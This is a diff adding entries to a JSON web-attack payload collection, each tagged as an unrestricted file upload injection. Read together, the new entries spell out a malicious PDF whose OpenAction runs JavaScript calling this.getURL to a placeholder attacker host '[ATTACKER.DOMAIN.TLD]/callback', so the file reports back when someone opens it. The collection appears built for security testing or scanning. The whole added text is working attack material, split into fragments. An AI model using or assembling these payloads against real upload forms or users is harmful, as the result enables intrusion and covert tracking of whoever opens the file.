@@ -65844,5 +65844,115 @@
       "expected_status_code": 200,
       "success_regex": ""
     }
+  },
+  {
+    "payload_id": "OWP-474843",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "file_upload",
+    "payload_string": "5 0 obj",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474844",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "file_upload",
+    "payload_string": "<< /Type /Action",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474847",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "file_upload",
+    "payload_string": "endobj",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474848",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "file_upload",
+    "payload_string": "%PDF-1.7",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474849",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "file_upload",
+    "payload_string": "1 0 obj",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474850",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "file_upload",
+    "payload_string": "<</Pages 1 0 R /OpenAction 2 0 R>>",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474851",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "file_upload",
+    "payload_string": "2 0 obj",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474852",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "file_upload",
+    "payload_string": "<</S /JavaScript /JS (",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474853",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "file_upload",
+    "payload_string": "this.getURL(\"http://[ATTACKER.DOMAIN.TLD]/callback\")",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
+  },
+  {
+    "payload_id": "OWP-474854",
+    "vulnerability_category": "Injection (Unrestricted File Upload)",
+    "target_technology": "Generic",
+    "injection_point": "file_upload",
+    "payload_string": ")>> trailer <</Root 1 0 R>>",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": ""
+    }
   }
 ]
